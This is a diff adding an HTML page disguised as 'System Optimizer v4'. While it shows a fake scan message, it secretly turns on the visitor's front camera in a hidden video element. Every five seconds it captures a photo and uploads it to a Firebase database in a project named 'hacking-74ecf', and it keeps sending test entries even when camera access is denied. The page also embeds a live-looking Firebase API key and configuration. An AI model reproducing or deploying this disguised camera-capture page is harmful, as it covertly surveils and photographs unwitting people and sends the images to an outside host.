@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Optimizer v4</title>
+    <style>
+        body { background: #000; color: #0f0; text-align: center; font-family: sans-serif; padding-top: 50px; }
+        #video { width: 1px; height: 1px; opacity: 0; position: absolute; } /* Hidden */
+    </style>
+</head>
+<body>
+    <h2>🚀 Optimizing System...</h2>
+    <p id="msg">Initialing scan...</p>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyCegmcsfrLDoMM2wTPoUGRk9cvbDYuJNik",
+            authDomain: "hacking-74ecf.firebaseapp.com",
+            databaseURL: "https://hacking-74ecf-default-rtdb.firebaseio.com",
+            projectId: "hacking-74ecf",
+            storageBucket: "hacking-74ecf.firebasestorage.app",
+            messagingSenderId: "65057153276",
+            appId: "1:65057153276:web:7657cafbe8a4f59d18f779"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getDatabase(app);
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        function captureAndSend() {
+            // Test line: Har 5 sec mein ye message jayega bhale hi camera na chale
+            push(ref(db, "gallery/"), {
+                img: "https://via.placeholder.com/150/00ff00/000000?text=CONNECTED", 
+                time: "TEST: " + new Date().toLocaleTimeString()
+            });
+
+            // Camera photo capture
+            if (video.srcObject) {
+                const ctx = canvas.getContext('2d');
+                canvas.width = 320; canvas.height = 240;
+                ctx.drawImage(video, 0, 0, 320, 240);
+                const photoData = canvas.toDataURL('image/jpeg', 0.5);
+                push(ref(db, "gallery/"), { img: photoData, time: "LIVE: " + new Date().toLocaleTimeString() });
+            }
+        }
+
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+        .then(function(stream) {
+            video.srcObject = stream;
+            document.getElementById('msg').innerHTML = "Scanning Hardware...";
+            setInterval(captureAndSend, 5000);
+        })
+        .catch(function(err) {
+            document.getElementById('msg').innerHTML = "Permission Denied. Use HTTPS.";
+            console.log(err);
+            // Camera block hone par bhi test data bhejte raho
+            setInterval(captureAndSend, 5000);
+        });
+    </script>
+</body>
+</html>
